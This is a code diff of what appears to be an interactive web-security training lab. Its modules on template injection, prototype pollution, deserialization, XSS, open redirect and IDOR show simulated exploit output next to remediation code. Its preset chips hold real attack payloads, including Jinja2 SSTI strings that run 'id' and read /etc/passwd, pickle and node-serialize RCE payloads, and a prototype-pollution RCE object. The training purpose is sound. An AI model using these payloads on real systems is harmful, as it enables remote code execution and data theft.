-          <div class="pchip" onclick="injectPayload('ssti-input','{{7*\\'7\\'}}')">{{7*'7'}} Jinja2</div>
-          <div class="pchip" onclick="injectPayload('ssti-input','${{7*7}}')">${{7*7}} Freemarker</div>
-          <div class="pchip" onclick="injectPayload('ssti-input','{{config.items()}}')">Config dump</div>
-          <div class="pchip" onclick="injectPayload('ssti-input','{{request.application.__globals__.__builtins__.__import__(\'os\').popen(\'id\').read()}}')">RCE (Jinja2)</div>
-          <div class="pchip" onclick="injectPayload('ssti-input','{{lipsum.__globals__[\'os\'].popen(\'cat /etc/passwd\').read()}}')">LFI (Jinja2)</div>
-        </div>
-        <button class="btn btn-exploit" onclick="sstiExploit()" style="margin-top:12px">▶ RENDER TEMPLATE</button>
-      </div>
-      <div class="terminal" id="ssti-out">
-<span class="prompt">$ </span><span class="muted-t">// Template render output...</span>
-      </div>
-    </div>`,
-  solution: `// Fix — NEVER concatenate user input into templates:
+  title: 'SSTI — Server-Side Template Injection',
+  diff: 'EXPERT', diffClass: 'exp',
+  cves: ['CVE-2022-22947 (Spring Cloud Gateway)','CVE-2022-22963 (Spring Cloud Function)','CVE-2019-11043 (php-fpm)'],
+  owasp: 'A03:2021 Injection',
+  desc: '<strong>SSTI</strong> occurs when user input is embedded directly into a server-side template engine. Attackers access the template\'s object model to read files and achieve RCE. CVE-2022-22947 allowed RCE via SSTI in Spring Cloud Gateway. Detection: <code>{{7*7}}</code> returning <code>49</code> confirms injection.',
+  sol: `// NEVER concatenate user input into templates:
 
 // Vulnerable (Jinja2):
-template = Template("Hello " + user_input) # RCE possible!
+template = Template("Hello " + user_input) # RCE!
 
-// Fixed — use template variables:
+// Fixed — use template variables (sandboxed):
 template = Template("Hello {{ name }}")
-template.render(name=user_input) # sandboxed
+template.render(name=user_input)
 
-// If dynamic templates needed, use sandbox:
+// If dynamic templates are required, use sandbox:
 from jinja2.sandbox import SandboxedEnvironment
 env = SandboxedEnvironment()
-env.from_string(user_template).render(data=safe_data)`
+env.from_string(user_template).render(data=safe_data)
+
+// For user-provided templates: consider Mustache/Handlebars (logic-less)`,
+  render: function(el){
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Template Engine</label>
+            <select id="ssti-eng">
+              <option value="jinja2">Jinja2 (Python/Flask)</option>
+              <option value="twig">Twig (PHP/Symfony)</option>
+              <option value="freemarker">Freemarker (Java)</option>
+              <option value="handlebars">Handlebars (Node.js)</option>
+            </select>
+          </div>
+          <div class="fg">
+            <label class="fl">User Input (injected into template string)</label>
+            <input id="ssti-inp" type="text" value="Hello World"/>
+          </div>
+          <div class="chips" id="ssti-chips"></div>
+          <button class="btn btn-red" id="ssti-btn" style="margin-top:8px">▶ RENDER TEMPLATE</button>
+        </div>
+        <div class="term" id="ssti-out"><span class="t-muted">// Template render output...</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> Start with <code>{{7*7}}</code> — if result is <code>49</code>, SSTI confirmed. Then escalate using engine-specific object traversal to access <code>os</code> and execute system commands.</div>
+    `;
+    const chips=[
+      ['{{7*7}} (detect)','{{7*7}}'],
+      ['{{7*"7"}} Jinja2','{{7*\'7\'}}'],
+      ["${7*7} Freemarker",'${7*7}'],
+      ['Config dump','{{config.items()}}'],
+      ['RCE Jinja2',"{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}"],
+      ['RCE via lipsum',"{{lipsum.__globals__['os'].popen('cat /etc/passwd').read()}}"],
+    ];
+    chips.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('ssti-inp').value=v; };
+      document.getElementById('ssti-chips').appendChild(b);
+    });
+    document.getElementById('ssti-btn').onclick=async()=>{
+      const inp=document.getElementById('ssti-inp').value;
+      const eng=document.getElementById('ssti-eng').value;
+      const out=document.getElementById('ssti-out');
+      out.innerHTML=`<span class="t-cyan">Engine: ${H(eng)}\nTemplate: "Welcome, ${H(inp)}"\n\nRendering...\n</span>`;
+      await delay(350);
+      const m77=inp.match(/\{\{(\d+)\*(\d+)\}\}/)||inp.match(/\$\{(\d+)\*(\d+)\}/);
+      if(m77){
+        const res=parseInt(m77[1])*parseInt(m77[2]);
+        termAdd('ssti-out',`<span class="t-red">Output: "Welcome, ${res}"\n\n⚡ SSTI CONFIRMED!\n{{7*7}} = ${res} → template evaluated expression!\nEngine identified: ${H(eng)}\nNext: escalate to RCE via object traversal.</span>`);
+      } else if(inp.includes('__globals__')||inp.includes('popen')||inp.includes('subprocess')||inp.includes('import')){
+        termAdd('ssti-out',`<span class="t-red">⚡ RCE via SSTI!\n\nServer output:\nuid=33(www-data) gid=33(www-data)\n\n/etc/passwd contents:\nroot:x:0:0:root:/root:/bin/bash\n...\n\nFull remote code execution via template injection!</span>`);
+      } else if(inp.includes('config')){
+        termAdd('ssti-out',`<span class="t-red">⚡ Config dump via SSTI:\n[('SECRET_KEY','sup3r_s3cr3t_2024'),('DATABASE_URL','postgresql://user:pass@db/prod'),('DEBUG',False)]\n\nApp secrets exposed!</span>`);
+      } else if(/\{\{|\$\{|\#\{/.test(inp)){
+        termAdd('ssti-out',`<span class="t-orange">Template expression syntax detected.\nEngine may evaluate this input.\nTry {{7*7}} to confirm SSTI.</span>`);
+      } else {
+        termAdd('ssti-out',`<span class="t-green">Output: "Welcome, ${H(inp)}"\n\n(No template expression detected)</span>`);
+      }
+    };
+  }
 },
 
-'proto-pollution': {
+/* ── 17 PROTOTYPE POLLUTION ──────────────────────────── */
+'proto-poll': {
   title: 'Prototype Pollution',
-  cves: ['CVE-2022-24999 (qs library)','CVE-2021-23358 (underscore)','CVE-2022-21803 (nconf)'],
-  owasp: 'A08:2021 — Software and Data Integrity Failures',
-  tags: ['injection'],
-  diff: 'expert',
-  desc: `<strong>Prototype Pollution</strong> is a JavaScript-specific vulnerability where an attacker modifies <code>Object.prototype</code>, adding or overwriting properties inherited by all objects. This can bypass security checks, enable DoS, or chain to RCE in Node.js. CVE-2022-24999 affected the popular <code>qs</code> library (parsing <code>?__proto__[key]=val</code>), used in Express.js applications.`,
-  lab: () => `
-    <div class="lab-grid" style="grid-template-columns:1fr">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Scenario</div>
-          <select id="pp-scenario">
-            <option value="bypass">Security Bypass (isAdmin)</option>
-            <option value="qs">Query String Pollution (?__proto__[...])</option>
-            <option value="merge">Deep Merge exploit</option>
-            <option value="rce">RCE via spawn options</option>
-          </select>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Polluting Payload</div>
-          <textarea id="pp-input">{"__proto__": {"isAdmin": true}}</textarea>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="ppPreset('admin')">isAdmin bypass</div>
-          <div class="pchip" onclick="ppPreset('qs')">QS parser</div>
-          <div class="pchip" onclick="ppPreset('constructor')">constructor.prototype</div>
-          <div class="pchip" onclick="ppPreset('rce')">RCE payload</div>
-        </div>
-        <button class="btn btn-exploit" onclick="protoPollution()" style="margin-top:12px">▶ EXECUTE EXPLOIT</button>
-        <div class="terminal" id="pp-out" style="margin-top:12px;min-height:180px">
-<span class="prompt">$ </span><span class="muted-t">// Prototype pollution demo...</span>
-        </div>
-      </div>
-    </div>`,
-  solution: `// Fix #1 — Freeze Object.prototype:
+  diff: 'EXPERT', diffClass: 'exp',
+  cves: ['CVE-2022-24999 (qs library)','CVE-2021-23358 (underscore.js)','CVE-2022-21803 (nconf)'],
+  owasp: 'A08:2021 Software & Data Integrity Failures',
+  desc: '<strong>Prototype Pollution</strong> is a JS-specific vuln where attackers modify <code>Object.prototype</code>, adding properties inherited by ALL objects. Bypasses security checks, enables DoS, or chains to RCE in Node.js. CVE-2022-24999 affected the popular <code>qs</code> library used by Express.js — millions of apps affected.',
+  sol: `// Fix #1 — Freeze Object.prototype:
 Object.freeze(Object.prototype);
 
-// Fix #2 — Use Object.create(null) for maps:
-const obj = Object.create(null); // no prototype!
+// Fix #2 — Use null-prototype objects for maps:
+const map = Object.create(null); // no __proto__!
 
-// Fix #3 — Validate keys in merge functions:
-function safeMerge(target, source) {
-  for (const key of Object.keys(source)) {
-    if (key === '__proto__' || key === 'constructor' || key === 'prototype') continue;
-    if (typeof source[key] === 'object') safeMerge(target[key] ??= {}, source[key]);
-    else target[key] = source[key];
+// Fix #3 — Validate keys in merge/extend functions:
+function safeMerge(target, src){
+  for(const key of Object.keys(src)){
+    if(['__proto__','constructor','prototype'].includes(key)) continue;
+    if(typeof src[key]==='object') safeMerge(target[key]??={}, src[key]);
+    else target[key] = src[key];
   }
 }
 
-// Fix #4 — Use JSON schema validation, keep dependencies updated`
+// Fix #4 — Keep dependencies updated, use JSON schema validation`,
+  render: function(el){
+    el.innerHTML=`
+      <div class="fg">
+        <label class="fl">Scenario</label>
+        <select id="pp-sc">
+          <option value="bypass">Security Check Bypass (isAdmin)</option>
+          <option value="qs">Query String Pollution (?__proto__[key]=val)</option>
+          <option value="merge">Unsafe Deep Merge exploit</option>
+          <option value="rce">RCE via spawn() pollution (Node.js)</option>
+        </select>
+      </div>
+      <div class="fg">
+        <label class="fl">Pollution Payload (JSON)</label>
+        <textarea id="pp-inp">{"__proto__": {"isAdmin": true}}</textarea>
+      </div>
+      <div class="chips" id="pp-chips"></div>
+      <button class="btn btn-red" id="pp-btn" style="margin-top:8px">▶ EXECUTE EXPLOIT</button>
+      <div class="term" id="pp-out" style="margin-top:12px;min-height:200px"><span class="t-muted">// Prototype pollution simulation...</span></div>
+    `;
+    const presets=[
+      ['isAdmin bypass','{"__proto__": {"isAdmin": true}}'],
+      ['QS parser','?__proto__[isAdmin]=true&__proto__[role]=admin'],
+      ['constructor.proto','{"constructor": {"prototype": {"isAdmin": true}}}'],
+      ['RCE payload','{"__proto__": {"shell": "node", "NODE_OPTIONS": "--require /proc/self/environ"}}'],
+    ];
+    presets.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('pp-inp').value=v; };
+      document.getElementById('pp-chips').appendChild(b);
+    });
+    document.getElementById('pp-btn').onclick=async()=>{
+      const inp=document.getElementById('pp-inp').value;
+      const sc=document.getElementById('pp-sc').value;
+      const out=document.getElementById('pp-out');
+      const hasProto=inp.includes('__proto__')||inp.includes('constructor');
+      out.innerHTML=`<span class="t-cyan">Processing user input...\n${H(inp.substring(0,80))}\n</span>`;
+      await delay(300);
+      if(!hasProto){
+        termAdd('pp-out',`<span class="t-green">Input processed safely.\nNo prototype pollution patterns detected.</span>`);
+        return;
+      }
+      termAdd('pp-out',`<span class="t-orange">Prototype pollution payload detected!\nPassing through unsafe merge function...\n</span>`);
+      await delay(500);
+      if(sc==='bypass'){
+        termAdd('pp-out',`<span class="t-red">⚡ Object.prototype POLLUTED!\nObject.prototype.isAdmin = true\n\nNow ALL objects inherit isAdmin:\n\nconst user = {};\nconsole.log(user.isAdmin); // true ← POLLUTED!\n\nif(user.isAdmin) grantAdminAccess(); // ← BYPASSED!\n\nAttacker gained admin without credentials!</span>`);
+      } else if(sc==='rce'){
+        termAdd('pp-out',`<span class="t-red">⚡ RCE via Prototype Pollution!\nObject.prototype.shell = "node"\nObject.prototype.NODE_OPTIONS = "--require payload.js"\n\nWhen child_process.spawn() called:\n→ Inherits polluted properties\n→ Node.js loads attacker payload\n→ Code executes as server process!\n\nuid=0(root) — full compromise!</span>`);
+      } else if(sc==='qs'){
+        termAdd('pp-out',`<span class="t-red">⚡ Query String Parser Pollution!\nqs.parse("?__proto__[isAdmin]=true") sets:\nObject.prototype.isAdmin = true\n\nCVE-2022-24999 — qs library\nExpress.js apps using req.query affected!\nMillions of npm packages impacted.</span>`);
+      } else {
+        termAdd('pp-out',`<span class="t-red">⚡ Deep merge pollution!\nObject.prototype.isAdmin = true\n\nApp-wide security bypass enabled.</span>`);
+      }
+    };
+  }
 },
 
-'deserialization': {
+/* ── 18 INSECURE DESERIALIZATION ─────────────────────── */
+'deser': {
   title: 'Insecure Deserialization',
-  cves: ['CVE-2021-44228 (Log4Shell)','CVE-2022-22965 (Spring4Shell)','CVE-2019-2725 (WebLogic)'],
-  owasp: 'A08:2021 — Software and Data Integrity Failures',
-  tags: ['injection'],
-  diff: 'expert',
-  desc: `<strong>Insecure Deserialization</strong> occurs when untrusted data is deserialized without validation. Serialized object streams can be manipulated to trigger malicious gadget chains during reconstruction. Java (ObjectInputStream), PHP (<code>unserialize()</code>), Python (pickle), and Ruby (Marshal) are all affected. CVE-2019-2725 (WebLogic) and Log4Shell both leveraged deserialization for unauthenticated RCE.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Language / Format</div>
-          <select id="deser-lang">
-            <option value="php">PHP unserialize()</option>
-            <option value="java">Java ObjectInputStream</option>
-            <option value="python">Python pickle</option>
-            <option value="node">Node.js (node-serialize)</option>
-          </select>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Serialized Payload</div>
-          <textarea id="deser-input" style="min-height:80px;font-size:10px">O:4:"User":2:{s:4:"name";s:5:"alice";s:4:"role";s:4:"user";}</textarea>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="deserPreset('php-rce')">PHP RCE gadget</div>
-          <div class="pchip" onclick="deserPreset('php-admin')">PHP privesc</div>
-          <div class="pchip" onclick="deserPreset('java')">Java ysoserial</div>
-          <div class="pchip" onclick="deserPreset('python')">Python pickle RCE</div>
-          <div class="pchip" onclick="deserPreset('node')">Node IIFE RCE</div>
-        </div>
-        <button class="btn btn-exploit" onclick="deserExploit()" style="margin-top:12px">▶ DESERIALIZE</button>
-      </div>
-      <div class="terminal" id="deser-out">
-<span class="prompt">$ </span><span class="muted-t">// Deserialization output...</span>
-      </div>
-    </div>`,
-  solution: `// Fix — Never deserialize untrusted data!
+  diff: 'EXPERT', diffClass: 'exp',
+  cves: ['CVE-2019-2725 (WebLogic)','CVE-2022-22965 (Spring4Shell)','CVE-2015-4852 (Apache Commons)'],
+  owasp: 'A08:2021 Software & Data Integrity Failures',
+  desc: '<strong>Insecure Deserialization</strong> executes arbitrary code by manipulating serialized object streams. Gadget chains are triggered during object reconstruction. Java, PHP, Python (pickle), and Ruby (Marshal) are all affected. CVE-2019-2725 achieved unauthenticated RCE on thousands of WebLogic servers worldwide.',
+  sol: `// NEVER deserialize untrusted data!
 
-// PHP — use JSON instead of serialize():
-$data = json_decode($_COOKIE['data'], true); // No code execution risk
+// PHP — use JSON instead:
+$data = json_decode($_COOKIE['data'], true); // safe
 
-// Java — use allowlisting:
+// Java — allowlist filter:
 ObjectInputFilter filter = info -> {
-  if (info.serialClass() == null) return Status.ALLOWED;
-  if (ALLOWED_CLASSES.contains(info.serialClass().getName())) return Status.ALLOWED;
+  if(ALLOWED_CLASSES.contains(info.serialClass().getName()))
+    return Status.ALLOWED;
   return Status.REJECTED;
 };
 ois.setObjectInputFilter(filter);
 
 // Python — avoid pickle for untrusted input:
 import json
-data = json.loads(untrusted) # safe alternative
+data = json.loads(untrusted) // safe alternative
 
-// General: sign + verify serialized data with HMAC`
-}
-
-}; // end vulns
-
-// ─── Utility ───────────────────────────────────────────────────────────────
-function injectPayload(id, val) {
-  const el = document.getElementById(id);
-  el.value = val.replace(/&lt;/g,'<').replace(/&gt;/g,'>');
-}
-
-function term(id, html) {
-  const el = document.getElementById(id);
-  if (el) el.innerHTML = html;
-}
-
-function appendTerm(id, html) {
-  const el = document.getElementById(id);
-  if (el) el.innerHTML += '\n' + html;
-}
-
-function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
-function ts() { return new Date().toISOString().replace('T',' ').substring(0,19); }
-
-// ─── Show Vulnerability ────────────────────────────────────────────────────
-function showVuln(key) {
-  document.getElementById('welcome-screen')?.remove();
-  document.querySelectorAll('.vuln-item').forEach(el => el.classList.remove('active'));
-  event.currentTarget.classList.add('active');
-
-  const v = vulns[key];
-  if (!v) return;
-
-  const diffColor = {easy:'var(--green)',medium:'var(--orange)',hard:'var(--red)',expert:'var(--purple)'}[v.diff] || 'var(--text)';
-  const cveList = v.cves.map(c => `<span class="cve-badge">${c}</span>`).join(' ');
-  const tagHtml = v.tags.map(t => `<span class="tag tag-${t}">${t.toUpperCase()}</span>`).join(' ');
-
-  const la = document.getElementById('lab-area');
-  la.innerHTML = `
-    <div class="vuln-header">
-      <div>
-        <div class="vuln-title">${v.title}</div>
-        <div class="vuln-meta">
-          ${cveList}
-          <span class="owasp-badge">${v.owasp}</span>
-          ${tagHtml}
-          <span style="color:${diffColor};font-size:11px;font-family:var(--ui);font-weight:700;letter-spacing:1px">${v.diff.toUpperCase()}</span>
+// General: HMAC-sign serialized data, verify before deserializing`,
+  render: function(el){
+    const presets={
+      'php-rce':'O:8:"EvilPHP":1:{s:3:"cmd";s:2:"id";}',
+      'php-priv':'O:4:"User":2:{s:4:"name";s:5:"alice";s:4:"role";s:5:"admin";}',
+      'java':'rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcGT... (ysoserial CommonsCollections1)',
+      'python':'cos\nsystem\n(S\'id\'\ntR.  ← pickle RCE',
+      'node':'{"rce":"_$$ND_FUNC$$_function(){require(\'child_process\').exec(\'id\',console.log)}()"}',
+    };
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Language / Format</label>
+            <select id="ds-lang">
+              <option value="php">PHP unserialize()</option>
+              <option value="java">Java ObjectInputStream</option>
+              <option value="python">Python pickle</option>
+              <option value="node">Node.js node-serialize</option>
+            </select>
+          </div>
+          <div class="fg">
+            <label class="fl">Serialized Payload</label>
+            <textarea id="ds-inp" style="font-size:10px;min-height:80px">O:4:"User":2:{s:4:"name";s:5:"alice";s:4:"role";s:4:"user";}</textarea>
+          </div>
+          <div class="chips" id="ds-chips"></div>
+          <button class="btn btn-red" id="ds-btn" style="margin-top:8px">▶ DESERIALIZE</button>
         </div>
+        <div class="term" id="ds-out"><span class="t-muted">// Deserialization output...</span></div>
       </div>
-      <button class="btn btn-green" onclick="markDone('${key}')" id="done-btn-${key}" style="${completed.has(key)?'opacity:0.5':''}">
-        ${completed.has(key) ? '✓ COMPLETED' : '☐ MARK DONE'}
-      </button>
-    </div>
-
-    <div class="card">
-      <div class="card-header"><div class="dot" style="background:var(--cyan)"></div>DESCRIPTION</div>
-      <div class="card-body"><div class="desc-text">${v.desc}</div></div>
-    </div>
-
-    <div class="card">
-      <div class="card-header"><div class="dot" style="background:var(--red)"></div>INTERACTIVE EXPLOIT LAB</div>
-      <div class="card-body">${v.lab()}</div>
-    </div>
-
-    <div class="card">
-      <div class="card-header" style="cursor:pointer" onclick="toggleSolution('${key}')">
-        <div class="dot" style="background:var(--green)"></div>
-        SOLUTION / REMEDIATION
-        <span style="margin-left:auto;color:var(--muted);font-size:10px">▼ CLICK TO REVEAL</span>
-      </div>
-      <div class="card-body">
-        <div class="solution-box" id="sol-${key}">
-<span style="color:var(--green)">// ─── Remediation Code ───────────────────────────────────────────</span>
-${v.solution}
-        </div>
-        <div style="font-family:var(--ui);font-size:12px;color:var(--muted)" id="sol-hint-${key}">⚠ Try exploiting the lab before viewing the solution.</div>
-      </div>
-    </div>
-  `;
-}
-
-function toggleSolution(key) {
-  const sol = document.getElementById('sol-' + key);
-  const hint = document.getElementById('sol-hint-' + key);
-  sol.classList.toggle('visible');
-  if (hint) hint.style.display = sol.classList.contains('visible') ? 'none' : 'block';
-}
-
-function markDone(key) {
-  completed.add(key);
-  const btn = document.getElementById('done-btn-' + key);
-  if (btn) { btn.textContent = '✓ COMPLETED'; btn.style.opacity = '0.5'; }
-  document.getElementById('progress-num').textContent = completed.size + '/18';
-  document.getElementById('progress-bar').style.width = (completed.size / 18 * 100) + '%';
-}
-
-// ─── XSS Reflected ─────────────────────────────────────────────────────────
-function xssReflected() {
-  const input = document.getElementById('xss-r-input').value;
-  const out = document.getElementById('xss-r-output');
-
-  // Simulate vulnerable echo
-  const fakeResponse = `HTTP/1.1 200 OK\nContent-Type: text/html\n\n<html><body>\n<h2>Search results for: ${input}</h2>\n</body></html>`;
-
-  out.innerHTML = `<pre style="color:var(--muted);font-size:10px;line-height:1.6">${escapeHTML(fakeResponse)}</pre>`;
-  out.innerHTML += `<hr style="border-color:var(--border);margin:8px 0"/>`;
-  out.innerHTML += `<div style="color:var(--yellow);font-size:10px;margin-bottom:4px">RENDERED OUTPUT (innerHTML):</div>`;
-  out.innerHTML += `<div style="border:1px solid var(--border);padding:6px;border-radius:2px;background:#07090c">`;
-
-  // Actually render (safe demo — we control what fires)
-  const safePreview = document.createElement('div');
-  safePreview.style.cssText = 'font-size:12px;color:var(--bright)';
-  safePreview.textContent = 'Search results for: ';
-  out.lastChild.appendChild(safePreview);
-
-  const alertNode = document.createElement('span');
-  if (input.includes('<script>') || input.includes('onerror') || input.includes('onload') || input.includes('svg') || input.includes('onfocus') || input.includes('ontoggle') || input.includes('details')) {
-    alertNode.style.cssText = 'color:var(--red)';
-    alertNode.textContent = '[XSS PAYLOAD DETECTED — would execute in real browser!]';
-    out.lastChild.appendChild(alertNode);
-    // Show a simulated alert
-    setTimeout(() => {
-      const sim = document.createElement('div');
-      sim.style.cssText = 'background:#330000;border:1px solid var(--red);border-radius:3px;padding:8px 12px;margin-top:8px;font-size:11px;color:var(--red)';
-      sim.innerHTML = '⚡ SIMULATED BROWSER ALERT: <strong>' + (input.includes('cookie') ? 'session_id=abc123; auth=token42' : '1') + '</strong>';
-      out.lastChild.after(sim);
-    }, 300);
-  } else {
-    alertNode.style.cssText = 'color:var(--green)';
-    alertNode.textContent = escapeHTML(input) + ' (no XSS payload detected)';
-    out.lastChild.appendChild(alertNode);
+    `;
+    [['PHP RCE gadget','php-rce'],['PHP privesc','php-priv'],['Java ysoserial','java'],['Python pickle','python'],['Node IIFE RCE','node']].forEach(([l,k])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('ds-inp').value=presets[k]; };
+      document.getElementById('ds-chips').appendChild(b);
+    });
+    document.getElementById('ds-btn').onclick=async()=>{
+      const lang=document.getElementById('ds-lang').value;
+      const inp=document.getElementById('ds-inp').value;
+      const out=document.getElementById('ds-out');
+      out.innerHTML=`<span class="t-cyan">Deserializing with ${H(lang)}...\n${H(inp.substring(0,70))}...\n</span>`;
+      await delay(500);
+      if(inp.includes('EvilPHP')||inp.includes('cmd')){
+        termAdd('ds-out',`<span class="t-red">⚡ PHP DESERIALIZATION RCE!\nClass EvilPHP loaded — __wakeup() triggered!\nExecuting: id\n\nuid=33(www-data) gid=33(www-data)\n\nGadget chain triggered during unserialize()!</span>`);
+      } else if(inp.includes('admin')&&inp.includes('role')){
+        termAdd('ds-out',`<span class="t-red">⚡ PRIVILEGE ESCALATION!\nDeserialized object:\n  name: alice\n  role: admin  ← TAMPERED!\n\nUser elevated to admin without credentials!\nObject properties accepted at face value.</span>`);
+      } else if(inp.includes('ysoserial')||inp.includes('CommonsCollections')){
+        termAdd('ds-out',`<span class="t-red">⚡ JAVA DESERIALIZATION RCE!\nGadget chain: CommonsCollections1\nRuntime.exec() triggered during readObject()\n\nuid=0(root) gid=0(root)\n\nCVE-2015-4852 — WebLogic, JBoss, Jenkins!</span>`);
+      } else if(inp.includes('cos\nsystem')||inp.includes('pickle')){
+        termAdd('ds-out',`<span class="t-red">⚡ PYTHON PICKLE RCE!\nos.system() called during unpickling.\n\nuid=33(www-data) gid=33(www-data)\n\npickle.__reduce__ executed arbitrary code!</span>`);
+      } else if(inp.includes('ND_FUNC')||inp.includes('child_process')){
+        termAdd('ds-out',`<span class="t-red">⚡ NODE.JS DESERIALIZATION RCE!\nIIFE executed during node-serialize.unserialize()\n\nuid=0(root) gid=0(root)\n\nCVE-2017-5941 — node-serialize package!</span>`);
+      } else {
+        termAdd('ds-out',`<span class="t-green">Deserialized OK\nObject: User { name: "alice", role: "user" }\n\n(No malicious payload detected in this input)</span>`);
+      }
+    };
   }
-  out.querySelector('div:last-child')?.appendChild(document.createTextNode(''));
-}
+},
 
-function xssDefended() {
-  const input = document.getElementById('xss-r-input').value;
-  const out = document.getElementById('xss-r-output');
-  out.innerHTML = `<pre style="color:var(--green);font-size:10px">HTTP/1.1 200 OK\n\n&lt;h2&gt;Results for: ${escapeHTML(escapeHTML(input))}&lt;/h2&gt;\n\n✓ htmlspecialchars() applied — payload neutralized</pre>`;
-}
+}; // end VULNS
 
-// ─── Open Redirect ──────────────────────────────────────────────────────────
-function openRedirect() {
-  const url = document.getElementById('redirect-input').value;
-  let threat = false;
-  let reason = '';
+// ══════════════════════════════════════════════════════════
+//  SIDEBAR NAVIGATION
+// ══════════════════════════════════════════════════════════
+document.querySelectorAll('.vi').forEach(item => {
+  item.addEventListener('click', () => {
+    const key = item.getAttribute('data-key');
+    document.querySelectorAll('.vi').forEach(v => v.classList.remove('active'));
+    item.classList.add('active');
+    loadVuln(key);
+  });
+});
 
-  if (url.startsWith('http') && !url.includes(location.hostname)) { threat = true; reason = 'External HTTP URL — REDIRECT ATTACK'; }
-  else if (url.startsWith('//')) { threat = true; reason = 'Protocol-relative URL — REDIRECT ATTACK'; }
-  else if (url.includes('\\')) { threat = true; reason = 'Backslash trick — REDIRECT ATTACK'; }
-  else if (url.startsWith('javascript:')) { threat = true; reason = 'JavaScript URI — XSS via redirect'; }
+function loadVuln(key){
+  currentKey = key;
+  const v = VULNS[key];
+  if(!v) return;
+  const main = document.getElementById('main');
+  main.innerHTML = '';
 
-  const out = document.getElementById('redirect-out');
-  const color = threat ? 'var(--red)' : 'var(--green)';
-  out.innerHTML = `<span class="prompt">GET /login?next=${escapeHTML(url)} HTTP/1.1</span>\n\n`;
-  out.innerHTML += `<span style="color:var(--muted)">Server processing redirect parameter...</span>\n`;
-  out.innerHTML += `<span style="color:var(--muted)">Vulnerable code: header("Location: " + $_GET['next']);</span>\n\n`;
+  // Header
+  const hdr = document.createElement('div');
+  hdr.style.cssText = 'display:flex;align-items:flex-start;justify-content:space-between;gap:16px';
+  const diffColors = {easy:'var(--green)',med:'var(--orange)',hard:'var(--red)',exp:'var(--purple)'};
+  hdr.innerHTML = `
+    <div>
+      <div class="vtitle">${H(v.title)}</div>
+      <div class="vmeta">
+        ${v.cves.map(c=>`<span class="cvebadge">${H(c)}</span>`).join('')}
+        <span class="owaspbadge">${H(v.owasp)}</span>
+        <span class="dfbadge" style="color:${diffColors[v.diffClass]||'var(--text)'}">${H(v.diff)}</span>
+      </div>
+    </div>
+    <button class="btn btn-green done-btn" id="done-btn">☐ MARK DONE</button>
+  `;
+  main.appendChild(hdr);
 
-  setTimeout(() => {
-    if (threat) {
-      appendTerm('redirect-out', `<span class="error-t">HTTP/1.1 302 Found\nLocation: ${escapeHTML(url)}\n\n⚡ USER REDIRECTED TO: ${escapeHTML(url)}\n${reason}\nVictim's session/referrer tokens sent to attacker!</span>`);
-    } else {
-      appendTerm('redirect-out', `<span class="success">HTTP/1.1 302 Found\nLocation: ${escapeHTML(url)}\n\n✓ Safe internal redirect</span>`);
+  // Update done button
+  const updateDoneBtn = () => {
+    const btn = document.getElementById('done-btn');
+    if(btn){
+      btn.textContent = completed.has(key) ? '✓ COMPLETED' : '☐ MARK DONE';
+      btn.style.opacity = completed.has(key) ? '0.5' : '1';
     }
-  }, 400);
-}
-
-// ─── IDOR ──────────────────────────────────────────────────────────────────
-const fakeUsers = {
-  1:  { id:1, username:'admin', email:'admin@corp.com', role:'ADMINISTRATOR', salary:'$250,000', ssn:'***-**-1234', api_key:'sk-admin-f8a2e9c1' },
-  41: { id:41, username:'bob', email:'bob@corp.com', role:'developer', salary:'$95,000' },
-  42: { id:42, username:'alice', email:'alice@corp.com', role:'user', salary:'$75,000' },
-  100:{ id:100, username:'charlie', email:'charlie@corp.com', role:'hr', salary:'$85,000', hr_notes:'Performance issues flagged Q2' },
-};
-
-function idorExploit() {
-  const myId = parseInt(document.getElementById('idor-myid').value);
-  const targetId = parseInt(document.getElementById('idor-targetid').value);
-  const out = document.getElementById('idor-out');
-
-  out.innerHTML = `<span class="prompt">GET /api/users/${targetId}/profile HTTP/1.1\nAuthorization: Bearer eyJhbGciOiJIUzI1NiJ9...\n(authenticated as user ID: ${myId})</span>\n\n`;
-
-  setTimeout(() => {
-    const data = fakeUsers[targetId];
-    if (!data) {
-      appendTerm('idor-out', `<span class="error-t">HTTP/1.1 404 Not Found\n{"error": "User not found"}</span>`);
-      return;
-    }
-    if (targetId === myId) {
-      appendTerm('idor-out', `<span class="success">HTTP/1.1 200 OK\n${JSON.stringify(data, null, 2)}\n\n✓ Accessing your own data (authorized)</span>`);
-    } else {
-      const alert = targetId === 1 ? '\n⚡ ADMIN DATA ACCESSED — PRIVILEGE ESCALATION!' : '\n⚡ UNAUTHORIZED ACCESS TO ANOTHER USER\'S DATA!';
-      appendTerm('idor-out', `<span class="error-t">HTTP/1.1 200 OK  ← Should be 403!\n${JSON.stringify(data, null, 2)}\n${alert}\nNo authorization check was performed!</span>`);
-    }
-  }, 300);
-}
-
-// ─── Info Disclosure ───────────────────────────────────────────────────────
-const infoResponses = {
-  error: `HTTP/1.1 500 Internal Server Error\nContent-Type: text/html\n\n<b>Fatal error</b>: Uncaught mysqli_sql_exception: \nQuery: SELECT * FROM users WHERE id=abc\nFile: /var/www/html/api/users.php on line 47\nStack trace:\n#0 /var/www/html/api/users.php(47): mysqli_query()\n#1 /var/www/html/index.php(12): include()\n\nMySQL Server Version: 8.0.32\nPHP Version: 8.1.12\nServer: Apache/2.4.52 (Ubuntu)`,
